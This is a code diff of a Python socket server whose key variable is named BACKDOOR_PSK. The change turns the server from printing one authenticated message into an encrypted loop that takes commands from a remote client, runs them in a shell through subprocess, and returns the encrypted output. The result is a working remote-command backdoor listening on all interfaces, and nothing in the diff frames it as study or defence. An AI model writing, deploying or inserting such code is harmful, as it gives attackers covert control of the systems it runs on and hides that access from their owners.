@@ -5,10 +5,11 @@ import os
 import secrets
 import socket
 import struct
+import subprocess
 
 from cryptography.fernet import Fernet, InvalidToken
 
-# Configure the server.
+#Configure the server.
 HOST = "0.0.0.0"
 PORT = 12345
 PSK_ENV_VAR = "BACKDOOR_PSK"
@@ -77,13 +78,25 @@ def main() -> None:
                         continue
 
                     client_socket.sendall(b"OK")
-                    encrypted_size = struct.unpack("!I", recv_exact(client_socket, 4))[0]
-                    if encrypted_size > MAX_ENCRYPTED_MESSAGE_SIZE:
-                        raise ValueError("Encrypted message exceeds the size limit.")
+                    while True:
+                        encrypted_command_size = struct.unpack("!I", recv_exact(client_socket, 4))[0]
+                        if encrypted_command_size > MAX_ENCRYPTED_MESSAGE_SIZE:
+                            raise ValueError("Encrypted command exceeds the size limit.")
 
-                    encrypted_message = recv_exact(client_socket, encrypted_size)
-                    message = fernet.decrypt(encrypted_message).decode("utf-8")
-                    print(f"Authenticated message from {address}: {message}")
+                        encrypted_command = recv_exact(client_socket, encrypted_command_size)
+                        command = fernet.decrypt(encrypted_command).decode("utf-8")
+
+                        if not command:
+                            break
+
+                        output = subprocess.run(command, shell=True, capture_output=True, text=True)
+
+                        encrypted_stdout = fernet.encrypt(output.stdout.encode("utf-8"))
+                        client_socket.sendall(struct.pack("!I", len(encrypted_stdout)) + encrypted_stdout)
+
+                        encrypted_stderr = fernet.encrypt(output.stderr.encode("utf-8"))
+                        client_socket.sendall(struct.pack("!I", len(encrypted_stderr)) + encrypted_stderr)
+
                 except InvalidToken:
                     print(f"Encrypted message from {address} could not be verified or decrypted.")
                 except (ConnectionError, OSError, UnicodeDecodeError, ValueError) as error:
